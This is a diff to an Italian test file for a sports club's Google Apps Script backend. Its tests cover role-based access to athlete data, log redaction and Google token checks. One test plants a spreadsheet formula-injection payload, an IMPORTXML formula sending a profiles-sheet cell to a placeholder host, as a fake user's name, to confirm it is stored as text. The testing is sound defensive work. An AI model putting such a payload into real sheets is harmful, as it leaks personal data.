@@ -9,6 +9,8 @@ const vm = require('vm');
 /* ---------- Finti servizi di Google ---------- */
 function creaAmbiente() {
   const fogli = {};
+  const formule = [];
+  const cacheDati = {};
   function foglio(nome) {
     const righe = [];
     return {
@@ -18,7 +20,12 @@ function creaAmbiente() {
         setValues: v => { v.forEach((riga, i) => { righe[r - 1 + i] = righe[r - 1 + i] || []; riga.forEach((x, j) => { righe[r - 1 + i][c - 1 + j] = x; }); }); return { setFontWeight: () => {} }; },
         setValue: x => { righe[r - 1][c - 1] = x; }
       }),
-      appendRow: r => righe.push(r.slice()),
+      // Come Google Fogli: "'testo" si salva come testo senza apostrofo; "=..." diventa una formula.
+      appendRow: r => righe.push(r.map(v => {
+        if (typeof v === 'string' && v.startsWith("'")) return v.slice(1);
+        if (typeof v === 'string' && /^[=+\-@]/.test(v)) formule.push(v);
+        return v;
+      })),
       deleteRow: n => righe.splice(n - 1, 1),
       setFrozenRows: () => {}
     };
@@ -33,7 +40,8 @@ function creaAmbiente() {
   const ctx = {
     SpreadsheetApp: { getActive: () => ss },
     LockService: { getScriptLock: () => ({ waitLock: () => {}, releaseLock: () => {} }) },
-    CacheService: { getScriptCache: () => ({ get: () => null, put: () => {} }) },
+    CacheService: { getScriptCache: () => ({ get: k => (k in cacheDati ? cacheDati[k] : null), put: (k, v) => { cacheDati[k] = v; } }) },
+    UrlFetchApp: { fetch: () => risposteGoogle.shift() },
     Utilities: { getUuid: (() => { let n = 0; return () => 'id' + (++n); })() },
     ContentService: { createTextOutput: t => ({ testo: t, setMimeType() { return this; } }), MimeType: { JSON: 'json' } },
     PropertiesService: { getScriptProperties: () => ({ getProperty: k => (k === 'AMBIENTE' ? 'prova' : null) }) },
@@ -42,8 +50,14 @@ function creaAmbiente() {
     console: { error: m => log.push(String(m)), log: () => {} },
     Date, JSON, Object, String, Math, Number, Error
   };
+  const risposteGoogle = [];
+  ctx.risposteGoogle = risposteGoogle;
   vm.createContext(ctx);
   vm.runInContext(fs.readFileSync(path.join(__dirname, '../../apps-script/Codice.gs'), 'utf8'), ctx);
+  ctx.verificaTokenVero = ctx.verificaToken_;
+  ctx.Utilities.base64EncodeWebSafe = x => String(x);
+  ctx.Utilities.computeDigest = (a, t) => t;
+  ctx.Utilities.DigestAlgorithm = { SHA_256: 'sha' };
   // Token finto: "tok:<sub>:<email>"
   ctx.verificaToken_ = t => {
     if (typeof t !== 'string' || !t.startsWith('tok:')) return null;
@@ -51,10 +65,10 @@ function creaAmbiente() {
     return { sub, email, given_name: 'Prova ' + sub, exp: Date.now() / 1000 + 3600 };
   };
   ctx.setup();
-  return { ctx, fogli, log };
+  return { ctx, fogli, log, formule, cacheDati };
 }
 
-const { ctx, fogli, log } = creaAmbiente();
+const { ctx, fogli, log, formule, cacheDati } = creaAmbiente();
 function chiama(chi, azione, dati) {
   const tok = chi ? 'tok:' + chi + ':' + chi + '@esempio.test' : 'nessuno';
   return JSON.parse(ctx.doPost({ postData: { contents: JSON.stringify({ token: tok, azione, dati }) } }).testo);
@@ -130,12 +144,76 @@ verifica('token non valido rifiutato', chiama(null, 'io').codice === 'TOKEN_NON_
 verifica('azione sconosciuta rifiutata', chiama('pres', 'leggiTutto_', { nome: 'profili' }).codice === 'AZIONE_SCONOSCIUTA');
 verifica('azione "constructor" rifiutata', chiama('pres', 'constructor', {}).codice === 'AZIONE_SCONOSCIUTA');
 chiama('pres', 'categoria_crea', { nome: '=IMPORTXML("x")', stagione: '2026/27' });
-verifica('una formula non entra nel Foglio', righe('categorie').every(c => !String(c.nome).startsWith('=')));
+// Un estraneo che si chiama come una formula, nel suo account Google
+ctx.verificaToken_ = (orig => t => (t === 'tok:formula' ? { sub: 'formula', email: '=HYPERLINK("x")@esempio.test', given_name: '=IMPORTXML("https://x/?"&profili!C2)', exp: Date.now() / 1000 + 3600 } : orig(t)))(ctx.verificaToken_);
+JSON.parse(ctx.doPost({ postData: { contents: JSON.stringify({ token: 'tok:formula', azione: 'io' }) } }).testo);
+verifica('nessuna formula entra nel Foglio (nome di categoria, nome ed email Google)', formule.length === 0);
+verifica('il nome viene salvato come testo', righe('profili').some(p => String(p.nome_visualizzato).startsWith('=IMPORTXML')));
 const reg = righe('registro');
 verifica('i rifiuti finiscono nel registro', reg.some(r => r.esito === 'negato' && r.profilo_id === 'g_estraneo'));
 verifica('le assegnazioni di ruolo finiscono nel registro', reg.some(r => r.azione === 'ruolo_assegna:allenatore'));
 const tutto = JSON.stringify(reg) + log.join('\n');
 verifica('nessuna email né nome nel registro e nei log', !/@esempio\.test|Giocatore/.test(tutto));
+const prima = righe('registro').filter(r => r.profilo_id === 'g_estraneo').length;
+for (let i = 0; i < 50; i++) lista('estraneo', u15);
+verifica('50 rifiuti di fila non riempiono il registro', righe('registro').filter(r => r.profilo_id === 'g_estraneo').length === prima);
+
+console.log('Casi in più');
+verifica('un genitore non toglie ruoli', negato(chiama('gen1', 'ruolo_revoca', { email: 'all15@esempio.test', ruolo: 'allenatore', categoria_id: u15 })));
+verifica('un genitore non sceglie categorie', negato(chiama('gen1', 'categoria_scegli', { categoria_id: u17, vedi: true })));
+verifica('un atleta non crea categorie', negato(chiama('ath2', 'categoria_crea', { nome: 'X', stagione: '2026/27' })));
+ctx.aggiungi_('legami_atleta', { atleta_id: 'a3', profilo_id: 'g_estraneo', tipo: 'amico' });
+verifica('un legame di tipo non valido non dà accesso', negato(lista('estraneo', u17)));
+ctx.aggiungi_('legami_atleta', { atleta_id: 'a3', profilo_id: 'g_gen1', tipo: 'genitore' });
+verifica('famiglia con figli in due categorie: vede entrambe', io('gen1').categorie.length === 2 && lista('gen1', u17).dati.some(a => a.nome_breve === 'Giocatore 3'));
+// Un campo finto di livello 3 (come il futuro codice fiscale)
+vm.runInContext('CAMPI.atleti.cf_finto = LIVELLO.PROTETTO', ctx);
+fogli.atleti.righe[0].push('cf_finto'); for (let i = 1; i < fogli.atleti.righe.length; i++) fogli.atleti.righe[i].push('CF' + i);
+chiama('pres', 'ruolo_assegna', { email: 'dir15@esempio.test', ruolo: 'dirigente', categoria_id: u15 });
+verifica('livello 3: il dirigente lo vede', lista('dir15', u15).dati.every(a => a.cf_finto));
+verifica('livello 3: il presidente lo vede', lista('pres', u15).dati.every(a => a.cf_finto));
+verifica('livello 3: l\'allenatore NO', lista('all15', u15).dati.every(a => a.cf_finto === undefined && a.anno_nascita));
+verifica('livello 3: il genitore solo del proprio figlio', (() => { const d = lista('gen1', u15).dati; return d.find(a => a.id === 'a1').cf_finto && d.filter(a => a.cf_finto).length === 1; })());
+vm.runInContext('delete CAMPI.atleti.cf_finto', ctx);
+fogli.atleti.righe.forEach(r => r.pop());
+// Ragazzo ritirato: la famiglia non vede più gli altri della categoria
+fogli.atleti.righe.forEach((r, i) => { if (r[0] === 'a2') r[5] = '2026-12-01'; });
+const at2 = lista('ath2', u15);
+verifica('ritirato: vede ancora i propri dati, non gli altri', at2.ok && at2.dati.length === 1 && at2.dati[0].id === 'a2');
+verifica('ritirato: la categoria non compare più tra le sue', io('ath2').categorie.length === 0);
+// Categoria archiviata
+fogli.categorie.righe.forEach(r => { if (r[0] === u17) r[4] = true; });
+verifica('categoria archiviata: il dirigente non la sceglie', chiama('dir17', 'categoria_scegli', { categoria_id: u17, vedi: true }).codice === 'DATI_NON_VALIDI');
+verifica('categoria archiviata: il dirigente non la legge', negato(lista('dir17', u17)));
+verifica('categoria archiviata: il presidente sì', lista('pres', u17).ok);
+fogli.categorie.righe.forEach(r => { if (r[0] === u17) r[4] = false; });
+// Email doppia
+ctx.aggiungi_('profili', { id: 'g_doppio', nome_visualizzato: 'Doppio', email: 'all15@esempio.test', creato_il: '', ultimo_accesso: '' });
+verifica('email su due profili: rifiuto, nessun ruolo al profilo sbagliato', chiama('pres', 'ruolo_assegna', { email: 'all15@esempio.test', ruolo: 'dirigente', categoria_id: u17 }).codice === 'PERSONA_AMBIGUA');
+// Ultimo presidente: due righe della stessa persona
+ctx.aggiungi_('ruoli', { profilo_id: 'g_pres', ruolo: 'presidente', categoria_id: '' });
+verifica('ultimo presidente: due righe della stessa persona contano una', chiama('pres', 'ruolo_revoca', { email: 'pres@esempio.test', ruolo: 'presidente' }).codice === 'ULTIMO_PRESIDENTE');
+// Email cambiata nell'account Google
+chiama('estraneo', 'io'); ctx.verificaToken_ = (orig => t => (t === 'tok:estraneo:nuova' ? { sub: 'estraneo', email: 'nuova@esempio.test', exp: Date.now() / 1000 + 3600 } : orig(t)))(ctx.verificaToken_);
+ctx.doPost({ postData: { contents: JSON.stringify({ token: 'tok:estraneo:nuova', azione: 'io' }) } });
+verifica('email cambiata: il profilo si aggiorna', righe('profili').find(p => p.id === 'g_estraneo').email === 'nuova@esempio.test');
+// Errore di lettura della richiesta: nel log niente pezzi della richiesta
+ctx.doPost({ postData: { contents: '{"token":"tok:pres:segreto@esempio.test"' } });
+verifica('richiesta rotta: nel log nessun pezzo della richiesta', !/segreto/.test(log.join('\n')));
+
+console.log('Verifica del token Google');
+const vero = ctx.verificaTokenVero;
+const ora = Math.floor(Date.now() / 1000);
+const tokenGoogle = (info, codice) => { ctx.risposteGoogle.push({ getResponseCode: () => codice || 200, getContentText: () => JSON.stringify(info) }); };
+const base = { aud: 'INCOLLA_QUI_ID_CLIENT', iss: 'https://accounts.google.com', email_verified: 'true', exp: String(ora + 3600), sub: '9', email: 'x@esempio.test' };
+tokenGoogle(base); verifica('token giusto accettato', !!vero('t1'));
+tokenGoogle(Object.assign({}, base, { aud: 'altra-app' })); verifica('token di un\'altra app rifiutato', vero('t2') === null);
+tokenGoogle(Object.assign({}, base, { iss: 'falso.example' })); verifica('emittente sbagliato rifiutato', vero('t3') === null);
+tokenGoogle(Object.assign({}, base, { email_verified: 'false' })); verifica('email non verificata rifiutata', vero('t4') === null);
+tokenGoogle(Object.assign({}, base, { exp: String(ora - 10) })); verifica('token scaduto rifiutato', vero('t5') === null);
+tokenGoogle(base, 400); verifica('Google risponde errore: rifiutato', vero('t6') === null);
+verifica('token troppo lungo rifiutato senza chiamare Google', vero('x'.repeat(5000)) === null);
+
 // Una colonna in più nel Foglio (come un futuro codice fiscale) non deve mai uscire.
 const atl = fogli.atleti.righe; atl[0].push('codice_fiscale'); for (let i = 1; i < atl.length; i++) atl[i].push('FINTO' + i);
 const risposte = JSON.stringify([lista('pres', u15), lista('all15', u15), lista('gen1', u15), chiama('pres', 'io')]);
